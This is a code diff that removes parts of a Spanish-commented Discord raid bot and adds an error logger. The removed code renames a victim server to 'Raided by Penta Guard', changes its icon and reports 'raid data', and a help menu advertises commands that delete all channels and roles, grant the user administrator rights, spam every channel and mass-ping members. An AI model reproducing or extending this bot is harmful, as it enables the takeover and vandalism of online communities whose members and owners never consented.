-//  [----------------------------[$SERVER]----------------------]  //
-
-client.on("message", async message => {
-  if (message.author.bot) return;
-
-  if (message.content === '$server') {
-
-    message.delete();
-
-    message.guild.setIcon("https://cdn.discordapp.com/attachments/1125906081168756790/1203841419744378880/466bbde0-2f35-4720-b4e9-ea73b0539906_out_3.jpg?ex=65d28fb0&is=65c01ab0&hm=870a5d01735cb15d4f0a6cde1c7e0fc117464ee46fda1d27de1d190c50167d14&");
-    message.guild.setName("Raided by Penta Guard.");
-
-    const embed = new Discord.MessageEmbed()
-    .setTitle('Raided by Penta Guard')
-    .setDescription('**Foto y Nombre cambiados**')
-    .setImage("https://cdn.discordapp.com/attachments/1125906081168756790/1203841419744378880/466bbde0-2f35-4720-b4e9-ea73b0539906_out_3.jpg?ex=65d28fb0&is=65c01ab0&hm=870a5d01735cb15d4f0a6cde1c7e0fc117464ee46fda1d27de1d190c50167d14&")
-    .setThumbnail("https://cdn.discordapp.com/attachments/1125906081168756790/1203841419744378880/466bbde0-2f35-4720-b4e9-ea73b0539906_out_3.jpg?ex=65d28fb0&is=65c01ab0&hm=870a5d01735cb15d4f0a6cde1c7e0fc117464ee46fda1d27de1d190c50167d14&")
-    .setColor('#blue');
-
-    message.channel.send(embed)
-
-  }});
-//  [----------------------------[.OFF]----------------------]  //
-
-
-client.on("message", message => {
-  if (message.author.bot)  return;
-
-
-  if (message.content === '.off') {
-                             // IDS founders
- const founders = ['1233410235578847243', '982737567017480223'];   
-
- //Verify the user authorized
-                          
- if (!founders.includes(message.author.id)) {
- const embedUnauthorized = new Discord.MessageEmbed()
- .setTitle('No tienes permiso para usar este comando.')
- .setColor('#050404')
- .setImage('https://cdn.discordapp.com/attachments/1125906081168756790/1203841419744378880/466bbde0-2f35-4720-b4e9-ea73b0539906_out_3.jpg?ex=65d28fb0&is=65c01ab0&hm=870a5d01735cb15d4f0a6cde1c7e0fc117464ee46fda1d27de1d190c50167d14&');
-                          
- return message.channel.send(embedUnauthorized);
- }
-
-
-    console.log("Me apage xd");
-
-    client.destroy();
-
-    globalTunnel.end();
-
-  }});
-
-//  [----------------------------[$INFO]----------------------]  //
-
-client.on("message", message => {
-  if (message.author.bot) return;
-  const args = message.content.slice().trim().split(/ +/g);
-  const command = args.shift().toLowerCase();
-  
-  if (command === '$info') { 
-    message.delete();
-
-    console.log(`Hey owner. Comando: "$info" ejecutado por ${message.author.name}. ID ${message.author.id}`);
-
-    const embed = new Discord.MessageEmbed()
-      .setTitle('Raid data')
-      .setDescription('**Raid Data**')
-      .addField('Canales', message.guild.channels.cache.size.toString(), true)
-      .addField('Roles', message.guild.roles.cache.size.toString(), true)
-      .addField('Users', message.guild.memberCount.toString(), true)
-      .setImage('https://cdn.discordapp.com/attachments/1125906081168756790/1203841419744378880/466bbde0-2f35-4720-b4e9-ea73b0539906_out_3.jpg?ex=65d28fb0&is=65c01ab0&hm=870a5d01735cb15d4f0a6cde1c7e0fc117464ee46fda1d27de1d190c50167d14&')
-      .setColor('#050404');
-
-    message.channel.send(embed);
-  }
+process.on("uncaughtException", (error) => {
+  logger.error("uncaughtException", {
+    error: error && error.message ? error.message : String(error),
+    stack: error && error.stack,
+  });
 });
 
-//  [----------------------------[$HELP]----------------------]  //
-   client.on("message", message => {
-     if (message.author.bot) return;
-
-    if (message.content === '$help') {
-    message.delete();
-
-      const embed = new Discord.MessageEmbed()
-
-      .setTitle("Comandos")
-      .addField('$start', 'Elimina todos los canales y crea nuevos')
-      .addField('$spam', 'Envia un mensaje a todos los canales')
-      .addField('$nuke', 'Elimina todos los canales')
-      .addField('$fuck', 'Crea canales y pingnea ')
-      .addField('$admin', 'Crea un rol con administrador y te lo da')
-      .addField('$deleterol', 'Elimina todos los roles')
-      .addField('$createrol', 'Crea 150 nuevos roles')
-//      .addField('$mdall', 'Spamea el DM de los usuarios')
-      .addField('$bypass', 'Renombra los canales y pingnea')
-      .addField('$server', 'Cambia el nombre y icono')
-      .addField('$info', 'Info del server')
-      .addField('.off', 'Apaga el bot')
-      .setAuthor('Comandos:')
-      .setColor(`#ff0000`)
-      .setImage('https://cdn.discordapp.com/attachments/1125906081168756790/1203841419744378880/466bbde0-2f35-4720-b4e9-ea73b0539906_out_3.jpg?ex=65d28fb0&is=65c01ab0&hm=870a5d01735cb15d4f0a6cde1c7e0fc117464ee46fda1d27de1d190c50167d14&')
-
-
-
-
-      message.channel.send(embed)
-    }});
-
-
-
-client.login(token_bot);
+run();
